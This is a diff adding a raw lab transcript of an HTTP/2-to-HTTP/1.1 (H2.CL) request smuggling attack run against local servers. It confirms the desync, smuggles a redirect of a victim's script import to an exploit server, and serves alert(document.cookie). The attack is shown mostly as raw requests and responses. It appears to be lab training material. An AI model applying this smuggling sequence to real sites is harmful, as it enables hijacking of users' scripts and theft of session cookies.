@@ -1,0 +1,22 @@
+﻿H2.CL request smuggling — raw transcript (local lab, verified)
+
+  frontend :3600  (real HTTP/2 server, h2c) → downgrades to HTTP/1.1 → backend :3001
+  exploit-server :8894  (serves /resources → alert(document.cookie))
+
+--- STEP 1: desync confirmed (follow-up gets the smuggled 404) ---
+POST / HTTP/2          Content-Length: 0
+DATA: "GET /hopefully404 HTTP/1.1\r\nHost: academy.lvh.me:3600\r\nContent-Length: 0\r\n\r\n"
+-> HTTP 404
+GET / HTTP/2           (follow-up, same connection)
+-> HTTP 404            <- the DATA was executed as /hopefully404  [H2.CL confirmed]
+
+--- STEP 2: redirect the victim's import to the exploit server ---
+POST / HTTP/2          Content-Length: 0
+DATA: "GET /resources HTTP/1.1\r\nHost: 127.0.0.1:8894\r\nContent-Length: 0\r\n\r\n"
+-> HTTP 404
+GET /resources/js/tracking.js HTTP/2
+-> HTTP 302  Location: http://127.0.0.1:8894/resources/   <- smuggled redirect
+
+--- STEP 3: exploit server ---
+GET http://127.0.0.1:8894/resources
+-> 200  alert(document.cookie)
